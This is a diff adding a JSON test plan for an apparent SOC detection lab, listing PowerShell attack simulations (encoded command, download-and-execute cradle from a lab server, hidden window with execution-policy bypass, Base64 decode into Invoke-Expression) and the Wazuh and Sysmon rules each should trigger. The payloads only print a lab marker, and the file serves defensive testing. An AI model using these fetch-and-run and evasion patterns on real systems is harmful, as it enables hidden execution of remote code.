@@ -1,0 +1,231 @@
+{
+  "about": "Scenario 2 safe PowerShell tests. s2-run-tests.ps1 runs them on win11-ep01; tests/test_scenario2_plan.py checks the expected rules offline. Every payload only prints a SOC-LAB-S2 marker.",
+  "marker": "SOC-LAB-S2",
+  "payload_url": "http://10.10.10.10:8000/s2-hello.ps1",
+  "tests": [
+    {
+      "id": "T1",
+      "title": "Encoded command",
+      "kind": "attack-sim",
+      "args": [
+        "-NoProfile",
+        "-EncodedCommand",
+        "{ENCODED}"
+      ],
+      "encode": "Write-Output 'SOC-LAB-S2-T1'",
+      "script_blocks": [
+        "Write-Output 'SOC-LAB-S2-T1'"
+      ],
+      "events": [
+        "Sysmon 1",
+        "Security 4688",
+        "PowerShell 4104"
+      ],
+      "wazuh_process": null,
+      "wazuh_script_blocks": [
+        null
+      ],
+      "python": [
+        "PY-PS-001"
+      ],
+      "parent": "powershell",
+      "wazuh_process_last": 92057,
+      "wazuh_script_blocks_last": [
+        91802
+      ],
+      "note": "Built-in 92057 (level 12) is tried before 100110 (level 10) when the parent is powershell.exe. T1b covers 100110."
+    },
+    {
+      "id": "T1b",
+      "title": "Encoded command started from cmd.exe",
+      "kind": "attack-sim",
+      "args": [
+        "-NoProfile",
+        "-EncodedCommand",
+        "{ENCODED}"
+      ],
+      "encode": "Write-Output 'SOC-LAB-S2-T1b'",
+      "script_blocks": [
+        "Write-Output 'SOC-LAB-S2-T1b'"
+      ],
+      "events": [
+        "Sysmon 1",
+        "Security 4688",
+        "PowerShell 4104"
+      ],
+      "wazuh_process": 100110,
+      "wazuh_script_blocks": [
+        null
+      ],
+      "python": [
+        "PY-PS-001"
+      ],
+      "parent": "cmd",
+      "wazuh_process_last": 100110,
+      "wazuh_script_blocks_last": [
+        91802
+      ]
+    },
+    {
+      "id": "T2",
+      "title": "Download cradle from the lab web server",
+      "kind": "attack-sim",
+      "args": [
+        "-NoProfile",
+        "-Command",
+        "IEX (New-Object Net.WebClient).DownloadString('{PAYLOAD_URL}')"
+      ],
+      "script_blocks": [
+        "IEX (New-Object Net.WebClient).DownloadString('{PAYLOAD_URL}')"
+      ],
+      "events": [
+        "Sysmon 1",
+        "Security 4688",
+        "PowerShell 4104",
+        "Sysmon 3"
+      ],
+      "wazuh_process": 100111,
+      "wazuh_script_blocks": [
+        100113
+      ],
+      "python": [
+        "PY-PS-001",
+        "PY-PS-002"
+      ],
+      "parent": "powershell",
+      "wazuh_process_last": 100111,
+      "wazuh_script_blocks_last": [
+        100113
+      ]
+    },
+    {
+      "id": "T3",
+      "title": "Hidden window with execution policy bypass",
+      "kind": "attack-sim",
+      "args": [
+        "-NoProfile",
+        "-WindowStyle",
+        "Hidden",
+        "-ExecutionPolicy",
+        "Bypass",
+        "-Command",
+        "Write-Output 'SOC-LAB-S2-T3'"
+      ],
+      "script_blocks": [
+        "Write-Output 'SOC-LAB-S2-T3'"
+      ],
+      "events": [
+        "Sysmon 1",
+        "Security 4688",
+        "PowerShell 4104"
+      ],
+      "wazuh_process": 100112,
+      "wazuh_script_blocks": [
+        null
+      ],
+      "python": [
+        "PY-PS-001"
+      ],
+      "parent": "powershell",
+      "wazuh_process_last": 100112,
+      "wazuh_script_blocks_last": [
+        91802
+      ]
+    },
+    {
+      "id": "T4",
+      "title": "Decode Base64 and run it as code",
+      "kind": "attack-sim",
+      "args": [
+        "-NoProfile",
+        "-Command",
+        "$p = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('V3JpdGUtT3V0cHV0ICdTT0MtTEFCLVMyLVQ0Jw==')); Invoke-Expression $p"
+      ],
+      "script_blocks": [
+        "$p = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('V3JpdGUtT3V0cHV0ICdTT0MtTEFCLVMyLVQ0Jw==')); Invoke-Expression $p"
+      ],
+      "events": [
+        "Sysmon 1",
+        "Security 4688",
+        "PowerShell 4104"
+      ],
+      "wazuh_process": null,
+      "wazuh_script_blocks": [
+        100114
+      ],
+      "python": [
+        "PY-PS-002"
+      ],
+      "parent": "powershell",
+      "wazuh_process_last": 92027,
+      "wazuh_script_blocks_last": [
+        100114
+      ]
+    },
+    {
+      "id": "B1",
+      "title": "Benign: ordinary admin command",
+      "kind": "benign",
+      "args": [
+        "-NoProfile",
+        "-Command",
+        "Get-Process | Select-Object -First 3 | Out-Null; Write-Output 'SOC-LAB-S2-B1'"
+      ],
+      "script_blocks": [
+        "Get-Process | Select-Object -First 3 | Out-Null; Write-Output 'SOC-LAB-S2-B1'"
+      ],
+      "events": [
+        "Sysmon 1",
+        "Security 4688",
+        "PowerShell 4104"
+      ],
+      "wazuh_process": null,
+      "wazuh_script_blocks": [
+        null
+      ],
+      "python": [],
+      "parent": "powershell",
+      "wazuh_process_last": 92027,
+      "wazuh_script_blocks_last": [
+        91815
+      ]
+    },
+    {
+      "id": "B2",
+      "title": "Benign: download a file without running it",
+      "kind": "benign",
+      "args": [
+        "-NoProfile",
+        "-Command",
+        "Invoke-WebRequest -UseBasicParsing -Uri '{PAYLOAD_URL}' -OutFile $env:TEMP\\s2-b2.txt; Write-Output 'SOC-LAB-S2-B2'"
+      ],
+      "script_blocks": [
+        "Invoke-WebRequest -UseBasicParsing -Uri '{PAYLOAD_URL}' -OutFile $env:TEMP\\s2-b2.txt; Write-Output 'SOC-LAB-S2-B2'"
+      ],
+      "events": [
+        "Sysmon 1",
+        "Security 4688",
+        "PowerShell 4104",
+        "Sysmon 3",
+        "Sysmon 11"
+      ],
+      "wazuh_process": null,
+      "wazuh_script_blocks": [
+        null
+      ],
+      "python": [],
+      "parent": "powershell",
+      "wazuh_process_last": 92028,
+      "wazuh_script_blocks_last": [
+        91816
+      ]
+    }
+  ],
+  "not_run": [
+    {
+      "id": "T5",
+      "title": "Office application starts PowerShell (100115, PY-PS-003)",
+      "reason": "Microsoft Office is not installed on win11-ep01. Stays pending lab validation."
+    }
+  ]
+}
